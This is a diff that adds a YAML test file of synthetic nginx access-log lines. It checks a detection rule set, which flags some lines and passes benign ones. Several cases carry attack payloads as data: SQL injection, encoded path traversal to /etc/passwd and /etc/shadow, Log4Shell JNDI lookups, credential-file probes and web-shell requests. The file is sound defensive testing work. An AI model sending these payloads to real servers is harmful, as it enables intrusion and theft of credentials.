@@ -1,0 +1,152 @@
+# nginx access log lines (log_format combined, and main from the nginx.org packages) as the agent reads
+# them from /var/log/nginx/access.log, decoded by the standard space (apache-access), then evaluated
+# against the nginx-homelab rules. Lines are synthetic, from ci/nginx-events.ts. Requests the standard
+# apache-http rules already catch must give no nginx-homelab finding.
+decode_space: standard
+queue: 49
+location: /var/log/nginx/access.log
+cases:
+  - name: "normal page view"
+    event: "203.0.113.10 - - [20/Dec/2026:10:15:30 +0000] \"GET /blog/wazuh-5/ HTTP/1.1\" 200 18432 \"https://www.example.test/\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    expect:
+      event.dataset: "apache-access"
+      source.ip: "203.0.113.10"
+      http.response.status_code: 200
+    rules: []
+  - name: "cached asset"
+    event: "203.0.113.10 - - [20/Dec/2026:10:15:30 +0000] \"GET /assets/app.css HTTP/2.0\" 304 0 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules: []
+  - name: "form login POST"
+    event: "203.0.113.11 - - [20/Dec/2026:10:15:30 +0000] \"POST /login HTTP/1.1\" 302 154 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules: []
+  - name: "search for the words union and select"
+    event: "203.0.113.12 - - [20/Dec/2026:10:15:30 +0000] \"GET /search?q=union+station+select+menu HTTP/1.1\" 200 9120 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules: []
+  - name: "ordinary 404"
+    event: "203.0.113.13 - - [20/Dec/2026:10:15:30 +0000] \"GET /favicon.ico HTTP/1.1\" 404 153 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules: []
+  - name: "IPv6 client"
+    event: "2001:db8::25 - - [20/Dec/2026:10:15:30 +0000] \"GET / HTTP/1.1\" 200 612 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    expect:
+      source.ip: "2001:db8::25"
+    rules: []
+  - name: "remote_user from auth_basic"
+    event: "203.0.113.14 - editor [20/Dec/2026:10:15:30 +0000] \"GET /admin/ HTTP/1.1\" 200 2048 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    expect:
+      user.name: "editor"
+    rules: []
+  - name: "curl health check"
+    event: "192.0.2.50 - - [20/Dec/2026:10:15:30 +0000] \"GET /healthz HTTP/1.1\" 200 2 \"-\" \"curl/8.5.0\""
+    rules: []
+  - name: "path starting with .env that is not a secret file"
+    event: "203.0.113.15 - - [20/Dec/2026:10:15:30 +0000] \"GET /docs/.envoy/listeners.html HTTP/1.1\" 200 3100 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules: []
+  - name: "PDF from an upload directory"
+    event: "203.0.113.16 - - [20/Dec/2026:10:15:30 +0000] \"GET /uploads/report-2026.pdf HTTP/1.1\" 200 88231 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules: []
+  - name: "upload handler outside an upload directory"
+    event: "203.0.113.16 - - [20/Dec/2026:10:15:30 +0000] \"POST /upload.php HTTP/1.1\" 200 230 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules: []
+  - name: "log_format main without a forwarded address"
+    event: "203.0.113.10 - - [20/Dec/2026:10:15:30 +0000] \"GET /blog/ HTTP/1.1\" 200 18432 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\" \"-\""
+    expect:
+      event.dataset: "apache-access"
+      source.ip: "203.0.113.10"
+    rules: []
+  - name: "SQL injection is left to the standard apache-http rule"
+    event: "198.51.100.7 - - [20/Dec/2026:10:15:30 +0000] \"GET /products?id=1%27%20UNION%20SELECT%20username,password%20FROM%20users--%20 HTTP/1.1\" 200 5120 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules: []
+  - name: "literal ../ is left to the standard rule"
+    event: "198.51.100.8 - - [20/Dec/2026:10:15:30 +0000] \"GET /download?file=../../../../etc/passwd HTTP/1.1\" 200 1800 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules: []
+  - name: ".git/config with 404 is left to the standard rule"
+    event: "198.51.100.10 - - [20/Dec/2026:10:15:30 +0000] \"GET /.git/config HTTP/1.1\" 404 153 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules: []
+  - name: "scanner user agent is left to the standard rule"
+    event: "198.51.100.11 - - [20/Dec/2026:10:15:30 +0000] \"GET /cgi-bin/test.cgi HTTP/1.1\" 404 153 \"-\" \"Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000003)\""
+    rules: []
+  - name: "two encoded ../ steps"
+    event: "198.51.100.8 - - [20/Dec/2026:10:15:30 +0000] \"GET /static/%2e%2e%2f%2e%2e%2fetc%2fpasswd HTTP/1.1\" 400 157 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    expect:
+      url.original: "/static/%2e%2e%2f%2e%2e%2fetc%2fpasswd"
+    rules:
+      - "Encoded path traversal in URI - {{source.address}}"
+  - name: "one encoded ../ step in a parameter"
+    event: "198.51.100.8 - - [20/Dec/2026:10:15:30 +0000] \"GET /files?name=..%2fconfig.php HTTP/1.1\" 200 120 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules:
+      - "Encoded path traversal in URI - {{source.address}}"
+  - name: "encoded traversal in capitals"
+    event: "198.51.100.8 - - [20/Dec/2026:10:15:30 +0000] \"GET /static/%2E%2E%2F%2E%2E%2Fetc%2Fshadow HTTP/1.1\" 400 157 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules:
+      - "Encoded path traversal in URI - {{source.address}}"
+  - name: "double-encoded traversal"
+    event: "198.51.100.8 - - [20/Dec/2026:10:15:30 +0000] \"GET /static/%252e%252e%252fetc%252fpasswd HTTP/1.1\" 400 157 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules:
+      - "Encoded path traversal in URI - {{source.address}}"
+  - name: "JNDI lookup in the user agent"
+    event: "198.51.100.12 - - [20/Dec/2026:10:15:30 +0000] \"GET / HTTP/1.1\" 200 612 \"-\" \"${jndi:ldap://198.51.100.12:1389/a}\""
+    rules:
+      - "JNDI lookup string in an HTTP request - {{source.address}}"
+  - name: "JNDI lookup URL-encoded in the query"
+    event: "198.51.100.12 - - [20/Dec/2026:10:15:30 +0000] \"GET /?x=%24%7Bjndi%3Aldap%3A%2F%2F198.51.100.12%2Fa%7D HTTP/1.1\" 200 612 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules:
+      - "JNDI lookup string in an HTTP request - {{source.address}}"
+  - name: "JNDI lookup in the referrer"
+    event: "198.51.100.12 - - [20/Dec/2026:10:15:30 +0000] \"GET / HTTP/1.1\" 200 612 \"${jndi:dns://198.51.100.12/a}\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    expect:
+      http.request.referrer: "${jndi:dns://198.51.100.12/a}"
+    rules:
+      - "JNDI lookup string in an HTTP request - {{source.address}}"
+  - name: "nested lookup hiding the jndi keyword"
+    event: "198.51.100.12 - - [20/Dec/2026:10:15:30 +0000] \"GET / HTTP/1.1\" 200 612 \"-\" \"${${lower:j}ndi:ldap://198.51.100.12/a}\""
+    rules:
+      - "JNDI lookup string in an HTTP request - {{source.address}}"
+  - name: "JNDI lookup in upper case in the user agent"
+    event: "198.51.100.12 - - [20/Dec/2026:10:15:30 +0000] \"GET / HTTP/1.1\" 200 612 \"-\" \"${JNDI:ldap://198.51.100.12:1389/a}\""
+    rules:
+      - "JNDI lookup string in an HTTP request - {{source.address}}"
+  - name: "JNDI lookup in mixed case, URL-encoded in the query"
+    event: "198.51.100.12 - - [20/Dec/2026:10:15:30 +0000] \"GET /?x=%24%7bjNdI%3Aldap%3A%2F%2F198.51.100.12%2Fa%7d HTTP/1.1\" 200 612 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules:
+      - "JNDI lookup string in an HTTP request - {{source.address}}"
+  - name: "dollar sign and the word jndi without a lookup"
+    event: "198.51.100.13 - - [20/Dec/2026:10:15:30 +0000] \"GET /search?q=jndi+tutorial&price=$10 HTTP/1.1\" 200 612 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules: []
+  - name: ".env probe answered 404"
+    event: "198.51.100.10 - - [20/Dec/2026:10:15:30 +0000] \"GET /.env HTTP/1.1\" 404 153 \"-\" \"Mozilla/5.0 (compatible; scan)\""
+    expect:
+      url.path: "/.env"
+      http.response.status_code: 404
+    rules:
+      - "Request for a secret or credentials file - {{source.address}}"
+  - name: ".env.production probe"
+    event: "198.51.100.10 - - [20/Dec/2026:10:15:30 +0000] \"GET /app/.env.production HTTP/1.1\" 404 153 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules:
+      - "Request for a secret or credentials file - {{source.address}}"
+  - name: "AWS credentials probe"
+    event: "198.51.100.10 - - [20/Dec/2026:10:15:30 +0000] \"GET /.aws/credentials HTTP/1.1\" 404 153 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules:
+      - "Request for a secret or credentials file - {{source.address}}"
+  - name: ".env answered 200"
+    event: "198.51.100.10 - - [20/Dec/2026:10:15:30 +0000] \"GET /.env HTTP/1.1\" 200 431 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules:
+      - "Request for a secret or credentials file - {{source.address}}"
+      - "Secret or credentials file served with status 200 - {{source.address}}"
+  - name: ".git/config answered 200"
+    event: "198.51.100.10 - - [20/Dec/2026:10:15:30 +0000] \"GET /.git/config HTTP/1.1\" 200 92 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules:
+      - "Secret or credentials file served with status 200 - {{source.address}}"
+  - name: "POST to a PHP file in uploads"
+    event: "198.51.100.15 - - [20/Dec/2026:10:15:30 +0000] \"POST /uploads/cmd.php HTTP/1.1\" 200 45 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules:
+      - "PHP file requested from an upload directory - {{source.address}}"
+  - name: "GET to a PHP file in wp-content/uploads"
+    event: "198.51.100.15 - - [20/Dec/2026:10:15:30 +0000] \"GET /wp-content/uploads/2026/12/x.php?cmd=id HTTP/1.1\" 200 12 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules:
+      - "PHP file requested from an upload directory - {{source.address}}"
+  - name: "CONNECT probe"
+    event: "198.51.100.14 - - [20/Dec/2026:10:15:30 +0000] \"CONNECT www.example.org:443 HTTP/1.1\" 400 157 \"-\" \"-\""
+    expect:
+      http.request.method: "CONNECT"
+    rules:
+      - "CONNECT request to a web server - {{source.address}}"
